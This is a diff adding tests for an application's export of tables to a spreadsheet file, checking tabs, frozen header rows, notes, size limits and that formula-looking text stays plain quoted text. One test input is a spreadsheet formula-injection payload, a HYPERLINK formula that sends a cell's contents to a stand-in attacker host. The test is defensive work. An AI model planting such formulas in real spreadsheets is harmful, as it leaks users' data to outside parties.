@@ -7,13 +7,17 @@ one tab per table, its cells numbers or texts, never formulas.
 """
 
 import html
+import io
 import json
 import uuid
+import zipfile
 from html.parser import HTMLParser
 from typing import Any
 
 import pytest
+from openpyxl import load_workbook
 
+from app.calculation.workbook import MAX_TEXT
 from app.schemas.answer_blocks import AnswerBlock, Chart, ChartCell, ChartColumn
 from app.schemas.search import CitedSource, PassageAddress
 from app.schemas.workflows import WorkflowFinal
@@ -28,6 +32,8 @@ from app.services.export_content import (
     document_of,
     spreadsheet_of,
 )
+from app.services.spreadsheet_file import spreadsheet_file
+from tests.fakes.drive import sheets_of
 
 # Only these tags, written by Forge; `style` only on the codes, `charset` only on `meta`.
 TAGS = {
@@ -353,3 +359,41 @@ def test_too_large() -> None:
     with pytest.raises(ResultTooLarge):  # escaped, it is larger than written
         document_of(Sent.of(result("<" * 600_000)), with_sources=True, sources=[])
     document_of(Sent.of(result("a" * 600_000)), with_sources=True, sources=[])
+
+
+# --- the file sent for a Sheet (ADR-0045) ---------------------------------------------------------
+
+
+def test_the_file_holds_the_same_tabs() -> None:
+    """AC-2, AC-5 (FR-7, FR-10, FR-11): the tabs, their header, the numbers and the note; a text
+    that looks like a formula stays one, and says it twice."""
+    hostile = '=HYPERLINK("https://evil.example/?x="&A1;"clic")'
+    text = f"{TWO_TABLES}\n\n| Nom | Valeur |\n|---|---|\n| {hostile} | -2+3 |\n"
+    sheets = spreadsheet_of(Sent.of(result(text, incomplete=True, limits=["volume"]))).sheets
+    data = spreadsheet_file(sheets)
+
+    found = sheets_of(data)
+    assert [s["properties"]["title"] for s in found] == [s["properties"]["title"] for s in sheets]
+    assert [values(sheet) for sheet in found] == [values(sheet) for sheet in sheets]
+    assert found[0]["data"][0]["rowData"][0]["values"][0]["note"] == INCOMPLETE
+    book = load_workbook(io.BytesIO(data))
+    assert [page.freeze_panes for page in book.worksheets] == ["A2"] * len(sheets)
+    for cell in book.worksheets[-1][2]:
+        assert (cell.data_type, bool(cell.quotePrefix)) == ("s", True)
+    with zipfile.ZipFile(io.BytesIO(data)) as package:
+        pages = [n for n in package.namelist() if n.startswith("xl/worksheets/sheet")]
+        read = b"".join(package.read(name) for name in pages)
+    assert pages and b"<f>" not in read and b"<hyperlink" not in read
+
+
+def test_a_cell_is_never_cut_nor_breaks_the_file() -> None:
+    def written(text: str) -> bytes:
+        return spreadsheet_file(
+            spreadsheet_of(Sent(f"| A |\n|---|\n| {text} |", frozenset(), False)).sheets
+        )
+
+    (sheet,) = sheets_of(written("un\x0bdeux"))
+    assert values(sheet)[1] == [("s", "un deux")]
+    written("a" * MAX_TEXT)
+    with pytest.raises(ResultTooLarge):
+        written("a" * (MAX_TEXT + 1))
